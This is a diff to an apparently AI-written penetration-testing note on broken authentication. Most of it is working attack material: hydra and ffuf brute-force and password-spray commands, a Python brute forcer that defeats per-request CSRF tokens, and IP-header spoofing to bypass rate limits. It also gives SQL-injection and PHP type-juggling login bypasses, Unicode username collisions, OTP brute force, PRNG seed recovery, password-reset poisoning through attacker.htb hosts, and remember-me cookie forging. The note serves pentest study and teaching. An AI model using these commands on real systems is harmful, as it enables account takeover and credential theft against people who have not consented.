@@ -19,7 +19,9 @@ Broken authentication is any flaw in how a web app verifies identity — letting
 | [[Tools/Auth/Hydra\|hydra]] | Network login brute-forcer / password spraying — HTTP forms plus SSH, FTP, RDP, SMB, mail, DB |
 | `seq` | Generate numeric token / OTP wordlists (`seq -w 0 9999`) |
 | `grep` / `awk` | Filter a leaked-password wordlist down to the target's password policy |
-| [SecLists](https://github.com/danielmiessler/SecLists) | Username & password wordlists (`xato-net-10-million-usernames.txt`, `rockyou.txt`) |
+| [SecLists](https://github.com/danielmiessler/SecLists) | Username & password wordlists (`/usr/share/seclists/Usernames/xato-net-10-million-usernames.txt`); rockyou is at `/usr/share/wordlists/rockyou.txt` on Kali (SecLists only ships it as `.tar.gz`) |
+| `python3` + `requests` | Brute force when each attempt needs a fresh anti-CSRF token (ffuf/hydra can't) — see [[#Logins with anti-CSRF tokens]] |
+| [php_mt_seed](https://github.com/openwall/php_mt_seed) | Recover a PHP `mt_rand`/`rand` seed from observed outputs |
 | `curl` | Quick manual probing and scripted requests |
 
 ---
@@ -71,13 +73,26 @@ When the response body *and* size match, the app can still leak through a side c
 
 | Side channel | Why it differs |
 |---|---|
-| **Response timing** | App only does a DB lookup / password-hash comparison for *valid* users — valid usernames come back slower. Measure with `ffuf`'s duration column or `curl -w "%{time_total}"`. |
+| **Response timing** | App only does a DB lookup / password-hash comparison for *valid* users — valid usernames come back slower. ffuf can filter on it directly (`-mt '>100'`); see below. |
 | **Password-reset endpoint** | "If that email exists we sent a link" vs. an immediate error reveals valid accounts. |
 | **Registration** | "Email already registered" confirms existing accounts. |
 | **Lockout behavior** | Only real accounts lock out after N failures → a lockout message confirms the user exists. |
 
+**Timing enumeration, step by step.** Calibrate with a name that surely doesn't exist and one you know does (your own test account), then fuzz with a threshold between the two:
+
+```bash
+# 1. Baseline — a few samples each
+for u in zz_no_such_user mytestuser; do printf '%-16s ' $u
+  for i in 1 2 3; do curl -s -o /dev/null -w '%{time_total} ' -X POST http://<TARGET_IP>/login -d "username=$u&password=x"; done; echo; done
+
+# 2. Fuzz, matching only slow responses; -t 1 keeps concurrency from smearing the timings
+ffuf -w users.txt:FUZZ -u http://<TARGET_IP>/login -X POST \
+  -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=x" -mt '>100' -t 1
+```
+Lab-verified against a mock that hashes only for valid users (~150 ms vs ~1 ms): `-mt '>100'` returned exactly the two real accounts.
+
 > [!note]
-> Timing-based enumeration is noisy and needs many samples to beat jitter — see the Whitebox-attacks angle in [[Password Attacks]]. Treat it as a fallback when response/size/status are all identical.
+> Timing-based enumeration is noisy over the internet — re-test hits, and use a **long** password (bcrypt/argon2 cost doesn't depend on length, but some apps hash only after other checks, which widens the gap). Treat it as a fallback when response/size/status are all identical.
 
 ---
 
@@ -98,7 +113,8 @@ hydra -C /usr/share/seclists/Passwords/Default-Credentials/ftp-betterdefaultpass
   ftp://<TARGET_IP>
 
 # Credential stuffing a web login with a breach combo file (-C = colon-separated combos)
-hydra -C combos.txt <TARGET_IP> http-post-form \
+# Non-80 port → -s; HTTPS → https-post-form
+hydra -C combos.txt -s <PORT> <TARGET_IP> http-post-form \
   "/login:username=^USER^&password=^PASS^:F=Invalid"
 ```
 
@@ -118,13 +134,13 @@ Once you have a valid user, a password-only login rests entirely on password str
 
 ```bash
 # Policy: ≥1 upper, ≥1 lower, ≥1 digit, ≥10 chars.
-# rockyou is ~14.3M lines; filtering drops it ~99% to ~150k.
-grep '[[:upper:]]' /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt \
+# rockyou is 14,344,392 lines; this filter leaves 151,646 (verified) — a ~99% cut.
+grep '[[:upper:]]' /usr/share/wordlists/rockyou.txt \
   | grep '[[:lower:]]' | grep '[[:digit:]]' | grep -E '.{10}' > custom_wordlist.txt
 
-# Same thing in one awk pass
-awk 'length($0) >= 10 && /[a-z]/ && /[A-Z]/ && /[0-9]/' \
-  /usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt > custom_wordlist.txt
+# Same thing in one awk pass — LC_ALL=C, or gawk warns on rockyou's non-UTF-8 bytes and skips them
+LC_ALL=C awk 'length($0) >= 10 && /[a-z]/ && /[A-Z]/ && /[0-9]/' \
+  /usr/share/wordlists/rockyou.txt > custom_wordlist.txt
 
 wc -l custom_wordlist.txt   # sanity-check the reduction
 ```
@@ -145,10 +161,42 @@ ffuf -w ./custom_wordlist.txt:FUZZ \
 ### The same login form with hydra
 
 ```bash
-# F= = failure string; ^USER^/^PASS^ are the injection points
-hydra -l admin -P ./custom_wordlist.txt <TARGET_IP> http-post-form \
+# F= = failure string; ^USER^/^PASS^ are the injection points; -s for a non-80 port
+hydra -l admin -P ./custom_wordlist.txt -s <PORT> <TARGET_IP> http-post-form \
   "/index.php:username=^USER^&password=^PASS^:F=Invalid username"
 ```
+
+### Lockout-aware password spray
+
+Spraying = **one password across every user, then wait** out the lockout observation window before the next password. Find the policy first (AD: `nxc smb <dc> -u u -p p --pass-pol`; web: ask, or read the lockout message on your own test account).
+
+```bash
+# One password per round, sleep past the lockout window (here 30 min) between rounds
+for pw in 'Winter2026!' 'Spring2026!' 'Company123!'; do
+  ffuf -s -w users.txt:FUZZ -u http://<TARGET_IP>/login -X POST \
+    -H "Content-Type: application/x-www-form-urlencoded" \
+    -d "username=FUZZ&password=$pw" -fr "Invalid credentials" -rate 5
+  sleep 1800
+done
+```
+
+### Logins with anti-CSRF tokens
+
+If the login form carries a per-request token (`csrf`, `__RequestVerificationToken`, `authenticity_token`), every ffuf/hydra attempt after the first fails with "invalid token" — and looks like a failed login. Fetch a fresh token for each try:
+
+```python
+# csrfbrute.py URL USER WORDLIST — adapt the regex/field names to the form
+import re, sys, requests
+URL, USER = sys.argv[1], sys.argv[2]
+s = requests.Session()                                   # keeps the session cookie the token is bound to
+for pw in open(sys.argv[3], encoding="latin-1"):
+    pw = pw.rstrip("\n")
+    tok = re.search(r'name="csrf" value="([^"]+)"', s.get(URL).text).group(1)
+    r = s.post(URL, data={"csrf": tok, "username": USER, "password": pw})
+    if "Invalid credentials" not in r.text:
+        print(f"[+] {USER}:{pw}"); break
+```
+Lab-verified against a mock that rotates the token per request. Burp alternative: Intruder + a **session-handling rule** that runs a macro (GET the login page, extract the token) before each request.
 
 > [!warning]
 > Per-account brute force **trips lockouts and generates noise/alerts**. On anything production-like, prefer **password spraying** (one likely password across many users) — full technique set in [[Login Brute Forcing]] and [[Password Attacks]]. Credential stuffing (breach `user:pass` pairs replayed) is the other high-yield, low-lockout path.
@@ -157,12 +205,12 @@ hydra -l admin -P ./custom_wordlist.txt <TARGET_IP> http-post-form \
 
 ## Rate-Limiting & Lockout Bypass
 
-Brute force / OTP attacks assume you can send many attempts. When the app rate-limits or locks out, these are the classic bypasses to test — most also apply directly to the [OTP brute force](#Bypassing%20MFA%20/%202FA) below:
+Brute force / OTP attacks assume you can send many attempts. When the app rate-limits or locks out, these are the classic bypasses to test — most also apply directly to the [[#OTP brute force]] below:
 
 | Technique | How |
 |---|---|
 | **Resend resets the counter** | Requesting a fresh OTP/token often zeroes the attempt counter — loop *request-code → try-a-batch* to brute force indefinitely. |
-| **IP-based limit via header spoofing** | Rotate `X-Forwarded-For:`, `X-Real-IP:`, `X-Client-IP:`, `X-Forwarded-Host:` per request (Burp Intruder / Match-and-Replace) to look like new clients. |
+| **IP-based limit via header spoofing** | Rotate `X-Forwarded-For:`, `X-Real-IP:`, `X-Client-IP:`, `True-Client-IP:`, `CF-Connecting-IP:` per request (Burp Intruder pitchfork, or ffuf `-mode pitchfork` with an IP list). Only works if the app keys the limit on a header it shouldn't trust. |
 | **Limit ≠ validation** | Even when limited, a *valid* code may still short-circuit to a different response (e.g. limited attempts return `401`, but the correct OTP returns `200`). Watch the response, not just the status. |
 | **Per-account vs. global** | A per-account lockout doesn't stop **spraying** one password across many accounts. |
 | **Parallelism / race** | Fire attempts concurrently (Burp Turbo Intruder, HTTP/2 single-packet) so many land before the counter updates. |
@@ -181,7 +229,7 @@ If the login query is built by string concatenation, comment out the password ch
 | Payload (username field) | Effect |
 |---|---|
 | `admin'-- -` | Log in as `admin`, comment out the rest of the query (the password check) |
-| `admin'#` | Same, MySQL `#` comment |
+| `admin'#` | Same, MySQL `#` comment — send `%23` if you type it into a URL/query string |
 | `' OR 1=1-- -` | First user in the table (often admin) |
 | `' OR '1'='1` | Always-true, no comment needed |
 | `') OR ('1'='1'-- -` | When the value is wrapped in parentheses |
@@ -218,8 +266,8 @@ Details in [[LDAP Injection]].
 
 ### Logic & type-juggling bypass
 
-- **PHP loose comparison (`==`)** — "magic hash" strings that hash to `0e[0-9]+` are read as `0 == 0` → true. If the app does `md5($input) == $stored` loosely, a magic-hash password can match. Strict `===` defeats it.
-- **Array injection** — sending `password[]=x` (array where a string is expected) can make `strcmp()`/hashing return `null`/`false`, which a sloppy check treats as a pass.
+- **PHP loose comparison (`==`)** — two strings that both look like `0e<digits>` compare as numbers (`0 == 0`). So `md5($input) == $stored` passes when the **stored** hash is itself a magic hash (or the app compares against `"0"`) and you submit another magic-hash input: `md5('240610708')` = `0e462097…` and `md5('QNKCDZO')` = `0e830400…` compare **equal** (verified, PHP 8.4). It does *not* match an ordinary stored hash. Strict `===` / `hash_equals()` defeats it.
+- **Array injection** — sending `password[]=x` (array where a string is expected): on **PHP 7** `strcmp(array, string)` returns `null` with a warning, and `if (strcmp(...) == 0)` / `!strcmp(...)` treats that as a match. On **PHP 8** it throws a `TypeError` (verified) — you get a 500, not a bypass, but the stack trace confirms the sink.
 - **Missing negative branch** — the app returns a session cookie / redirect even on failure; drop the failure response in Repeater and replay the success path.
 
 ---
@@ -236,16 +284,19 @@ Case conversion is not symmetric, and which direction the app folds decides whic
 
 | Codepoint | `.upper()` | `.lower()` | Collides when the app… |
 |---|---|---|---|
-| `K` U+212A KELVIN SIGN | `ADMINK` | **`admink`** | **lowercases** — `"adminK".lower() == "admink"` |
+| `K` U+212A KELVIN SIGN (looks like `K`) | `ADMINK` | **`admink`** | **lowercases** — `"admin\u212a".lower() == "admink"`; NFKC also maps it to ASCII `K` |
 | `ı` U+0131 DOTLESS I | **`ADMIN`** | `admın` | **uppercases** — `"admın".upper() == "ADMIN"` |
 | `ﬀ` U+FB00 LIGATURE FF | `FF` | `ﬀ` | **casefolds or NFKC-normalizes** (both give `ff`) |
 | `İ` U+0130 DOTTED I | `İ` | `i̇` (2 chars) | lowercases — and note the **length changes**, which breaks length checks |
 
 ```bash
-# Confirm the direction before you spend a registration attempt
-python3 -c "print('adminK'.lower())"      # -> admink   (Kelvin sign folds down)
-python3 -c "print('admın'.upper())"       # -> ADMIN    (dotless i folds up)
-python3 -c "print('\uFB00'.casefold())"   # -> ff
+# Confirm the direction before you spend a registration attempt.
+# Use \u escapes — the Kelvin sign is visually identical to K, so a pasted "K" is usually plain ASCII.
+python3 -c "print('admin\u212a'.lower())"   # -> admink   (Kelvin sign folds down)
+python3 -c "print('adm\u0131n'.upper())"    # -> ADMIN    (dotless i folds up)
+python3 -c "print('\uFB00'.casefold())"     # -> ff
+# The raw bytes to put in the request body (URL-encoded UTF-8):
+python3 -c "import urllib.parse; print(urllib.parse.quote('admin\u212a'))"   # -> admin%E2%84%AA
 ```
 
 > [!warning] A lowercase-normalizing app is **not** vulnerable to the dotless-`ı` payload, and an uppercase-normalizing one is not vulnerable to the Kelvin sign. Probe which way it folds first — register a throwaway `TestUser` and see how it's echoed back — then pick the matching codepoint. Firing all of them blindly just burns registration attempts and lands you in the logs.
@@ -257,11 +308,19 @@ Register "Admin"      → app's uniqueness check is case-SENSITIVE  (passes)
                       → login/reset lookup is case-INSENSITIVE    (resolves to admin)
 
 Register "admin "     → trailing space makes it "unique" to the app
-                      → many SQL collations compare with PAD SPACE, ignoring trailing
-                        spaces, so the lookup matches admin
+                      → PAD SPACE collations ignore trailing spaces, so the lookup matches admin
 ```
 
 - **Collation does the folding for you.** A column on a `_ci` collation (`utf8mb4_general_ci`, `utf8mb4_0900_ai_ci`) compares **case-insensitively**, and `_ai_` ones are **accent-insensitive** too — so `admin`, `ADMIN` and `admín` are one value to the database even when the application's own `==` said they were three. Check the column's collation if you can read the schema.
+- **Which databases ignore the trailing space** (PAD SPACE):
+
+  | DB / collation | `'admin' = 'admin '` |
+  |---|---|
+  | MariaDB default (`utf8mb4_uca1400_ai_ci`, 11.x), `utf8mb4_general_ci` | **true** — lab-verified on MariaDB 11.8, which also matched `admín` |
+  | MariaDB `*_nopad_*` collations | false (lab-verified) |
+  | MySQL 8 default `utf8mb4_0900_ai_ci` | **false** — the `0900` collations are NO PAD (MySQL docs); older `utf8mb4_general_ci` columns still pad |
+  | SQL Server | true (ANSI padding on comparison) |
+  | PostgreSQL `varchar`/`text` | false — only `char(n)` ignores trailing spaces |
 - **Truncation (legacy).** Where a column is `VARCHAR(20)` and the server runs in **non-strict** SQL mode, an over-long value is silently cut — `"admin" + 15 spaces + "x"` stores as `admin`. Strict mode has been the default since MySQL 5.7, so treat this as a legacy-stack check, not a first move.
 
 ### Email identifier tricks
@@ -302,7 +361,7 @@ seq -w 0 9999 > tokens.txt
 ffuf -w ./tokens.txt:FUZZ \
   -u "http://<TARGET_IP>/reset_password.php?token=FUZZ" \
   -fr "The provided token is invalid"
-# Hit → visit /reset_password.php?token=<FUND> to set a new password → takeover
+# Hit → visit /reset_password.php?token=<FOUND> to set a new password → takeover
 ```
 
 > [!tip]
@@ -332,7 +391,7 @@ function generate_activation_code() {
 | 1 hour | 3,600 |
 | 1 day | 86,400 |
 
-**Procedure:**
+**Procedure** (lab-verified on PHP 8.4: the function above, seeded at request time, was regenerated from the `Date:` header epoch within the 6-candidate window):
 
 ```bash
 # 1. Trigger the token (register / request reset) and capture the Date header
@@ -360,7 +419,15 @@ ffuf -w codes.txt -u 'https://<TARGET>/activate.php?code=FUZZ' -k -mr 'Account a
 > [!tip]
 > The window only needs to extend **backwards** from the `Date:` header — `time()` is called during request processing, before the response is stamped, so the true seed is always ≤ the header epoch.
 
-**Other guessable seeds and sources worth testing:** `uniqid()` (microtime-based — add microsecond brute force), `mt_rand()` without any `srand` (state recoverable from ~624 consecutive outputs), incrementing IDs, `md5(email)`, `md5(username . date)`, and anything base64 that decodes to something structured.
+**Other guessable seeds and sources worth testing:** `uniqid()` (hex of the microsecond timestamp — `uniqid()` = 8 hex chars of seconds + 5 of microseconds, so the server time narrows it to ~10^6 candidates), `mt_rand()` auto-seeded with no `srand` (32-bit seed — recover it from one or more observed outputs with **php_mt_seed**, then predict everything after), incrementing IDs, `md5(email)`, `md5(username . date)`, and anything base64 that decodes to something structured.
+
+```bash
+# php_mt_seed: give it an observed mt_rand() output (or a range per output) → candidate seeds
+git clone https://github.com/openwall/php_mt_seed && cd php_mt_seed && make
+./php_mt_seed 509016265           # one full mt_rand() output (here from mt_srand(1234567))
+# → seed = 0x0012d687 = 1234567 (PHP 7.1.0+)   plus a false positive or two — confirm each by replaying
+```
+Lab-verified: the full 2^32 sweep took about a minute on the Kali VM and listed the real seed. For outputs drawn from a range (e.g. one char of `rand(0,61)` per position) pass `min max` per output — see the tool's README.
 
 **Correct construction, for the report:** `random_bytes()` / `bin2hex(random_bytes(16))` in PHP, `secrets` in Python, `crypto.randomBytes` in Node — a CSPRNG, never `rand`/`mt_rand`/`uniqid`.
 
@@ -386,7 +453,7 @@ curl -s -X POST http://<TARGET_IP>/forgot_password.php \
 ```
 
 > [!warning]
-> Reset poisoning needs the victim to click, but leaks the **real** token for their account — it beats brute force when tokens are strong. Also check `X-Forwarded-For`, dangling-markup, and the `Referer` header as alternate injection points for the link host.
+> Reset poisoning needs the victim to click (or a mail scanner that pre-fetches links), but leaks the **real** token for their account — it beats brute force when tokens are strong. Other places the link host can come from: `X-Host`, `X-Forwarded-Server`, `Forwarded: host=attacker.htb`, a duplicate `Host` header, an absolute URL in the request line (`POST http://attacker.htb/forgot_password.php`), or a port suffix (`Host: target.htb:@attacker.htb`). Point it at a Burp Collaborator / interactsh domain and test against **your own** account — the token arriving in your logs is the proof.
 
 ### Other reset-flow abuses
 
@@ -407,7 +474,9 @@ MFA is only as strong as its weakest step. A password-form module's job is to at
 
 ### OTP brute force
 
-The single most common flaw: a short numeric OTP + **no rate limiting** + generous expiry = ~1-in-10,000 per try, trivial with Intruder/ffuf.
+The single most common flaw: a short numeric OTP + **no rate limiting** + generous expiry. A 4-digit code is 10,000 tries at worst; a 6-digit one is 1,000,000 — hours with ffuf, still feasible with no limiter.
+
+> [!note] **TOTP changes every 30 s — that doesn't stop a brute force.** You aren't trying to enumerate the space before it rotates; each guess simply has a fixed chance of matching whatever code is current. With the usual ±1-step drift window, ~3 codes are valid at any moment, so a 6-digit TOTP falls after ~333,000 guesses on average. A static emailed/SMS code with a long expiry is easier still.
 
 ```bash
 # 6-digit OTP, all codes; carry the session cookie from the password step
@@ -420,7 +489,7 @@ ffuf -w ./otps.txt:FUZZ \
   -fr "Invalid code"
 ```
 
-Combine with the [rate-limit bypasses](#Rate-Limiting%20&%20Lockout%20Bypass) above if a limiter is present (resend-resets-counter is the usual win).
+Combine with the [[#Rate-Limiting & Lockout Bypass|rate-limit bypasses]] above if a limiter is present (resend-resets-counter is the usual win).
 
 ### Flow bypass (skip the 2FA step)
 
@@ -506,8 +575,11 @@ A "keep me logged in" feature sets a long-lived cookie — a second, often weake
 
 ```bash
 # Inspect a remember-me cookie's structure
-echo 'YWRtaW46MjFiNzJjMGI3YWRjNTBjZmQ0N2E=' | base64 -d
-# admin:<hash> → crack the hash (hashcat) or just re-encode as another user
+echo 'YWRtaW46NDgyYzgxMWRhNWQ1YjRiYzZkNDk3ZmZhOTg0OTFlMzg=' | base64 -d
+# admin:482c811da5d5b4bc6d497ffa98491e38   ← md5("password123")
+echo '482c811da5d5b4bc6d497ffa98491e38' > h.txt && hashcat -m 0 h.txt /usr/share/wordlists/rockyou.txt
+# Forge for another user once you know the scheme (needs THEIR hash — or just their user id if that's all it holds):
+printf 'carlos:%s' "$(printf 'guess' | md5sum | cut -d' ' -f1)" | base64 -w0
 ```
 
 > [!note]
@@ -521,13 +593,15 @@ echo 'YWRtaW46MjFiNzJjMGI3YWRjNTBjZmQ0N2E=' | base64 -d
 |---|---|
 | Enumerate users (diff error) | `ffuf -w users.txt:FUZZ -u .../login -X POST -d "username=FUZZ&password=x" -fr "Unknown user"` |
 | Find the app's fold direction | Register `TestUser`, see if it echoes back as `testuser` |
-| Collide on a lowercasing app | Register `adminK` (`K` = U+212A Kelvin) → `.lower()` = `admink` |
-| Collide on an uppercasing app | Register `admın` (`ı` = U+0131 dotless i) → `.upper()` = `ADMIN` |
-| Collide via whitespace | Register `"admin "` — PAD SPACE collations ignore the trailing space on lookup |
+| Collide on a lowercasing app | Register `admin%E2%84%AA` (U+212A Kelvin) → `.lower()` = `admink` |
+| Collide on an uppercasing app | Register `adm%C4%B1n` (U+0131 dotless i) → `.upper()` = `ADMIN` |
+| Collide via whitespace | Register `"admin "` — PAD SPACE collations (MariaDB, MSSQL, MySQL `general_ci`) ignore it; MySQL 8 `0900` doesn't |
 | Collide via email alias | `victim+x@gmail.com` / `vic.tim@gmail.com` deliver to `victim@gmail.com` |
 | Prove a collision safely | Issue a reset for the lookalike, confirm it resolves to your **other test account** |
-| Enumerate via timing | `curl -o /dev/null -s -w "%{time_total}\n" ...` per candidate; slower = valid |
-| Filter wordlist to policy | `awk 'length($0)>=10 && /[a-z]/ && /[A-Z]/ && /[0-9]/' rockyou.txt > wl.txt` |
+| Enumerate via timing | baseline with `curl -w '%{time_total}'`, then `ffuf ... -mt '>100' -t 1` |
+| Brute force behind a CSRF token | `requests.Session()` loop: GET form → regex token → POST (see section) |
+| Spray safely | one password × all users per round, `sleep` past the lockout window |
+| Filter wordlist to policy | `LC_ALL=C awk 'length($0)>=10 && /[a-z]/ && /[A-Z]/ && /[0-9]/' /usr/share/wordlists/rockyou.txt > wl.txt` |
 | Brute-force password (ffuf) | `ffuf -w wl.txt:FUZZ -u .../login -X POST -d "username=admin&password=FUZZ" -fr "Invalid"` |
 | Brute-force password (hydra) | `hydra -l admin -P wl.txt <IP> http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid"` |
 | Default / stuffing creds | `hydra -C combos.txt <IP> http-post-form "/login:username=^USER^&password=^PASS^:F=Invalid"` |
@@ -544,5 +618,5 @@ echo 'YWRtaW46MjFiNzJjMGI3YWRjNTBjZmQ0N2E=' | base64 -d
 ---
 
 *Created: 2026-07-31*
-*Updated: 2026-09-25*
-*Model: claude-opus-5*
+*Updated: 2026-12-21*
+*Model: claude-opus-5-5*
